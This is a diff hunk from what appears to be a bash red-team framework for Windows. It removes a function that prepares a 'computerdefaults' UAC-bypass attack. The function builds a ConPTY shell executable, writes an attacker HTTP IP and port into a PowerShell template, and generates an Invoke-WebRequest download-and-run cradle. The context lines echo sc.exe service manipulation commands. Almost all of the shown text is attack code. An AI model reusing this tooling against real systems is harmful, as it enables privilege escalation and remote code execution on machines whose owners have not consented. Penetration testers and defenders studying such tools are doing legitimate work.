@@ -927,27 +927,3 @@ create_modify_service() {
     echo "sc.exe start $service_name"
     echo "sc.exe sidtype $service_name none"
 }
-
-
-perform_uac_bypass_computerdefaults() {
-    if [[ -z $target_binary ]]; then
-        local target_architecture="x86"    
-        build_conpty_exe
-        target_binary=$target_build_dir/$output_file
-    fi
-    if [[ -z $target_location ]]; then
-        set_windows_temp_dir
-        target_location="$temp_dir\\$output_file"
-    fi
-    echo "target_binary: $target_binary"
-    echo "target_location: $target_location"    
-    local target_binary_escaped=$(escape_sed $target_binary)
-    local target_location_escaped=$(escape_sed $target_location)
-    local target_psfile="uac_bypass_computerdefaults_${output_file}.ps1"
-    cp $SCRIPTDIR/../ps1/uac_bypass_computerdefaults.ps1 $target_psfile
-    sed -i "s/{target_binary}/$target_binary_escaped/g" $target_psfile
-    sed -i "s/{target_location}/$target_location_escaped/g" $target_psfile
-    sed -i "s/{http_ip}/$http_ip/g" $target_psfile
-    sed -i "s/{http_port}/$http_port/g" $target_psfile
-    generate_iwr_cradle "$target_psfile"
-}
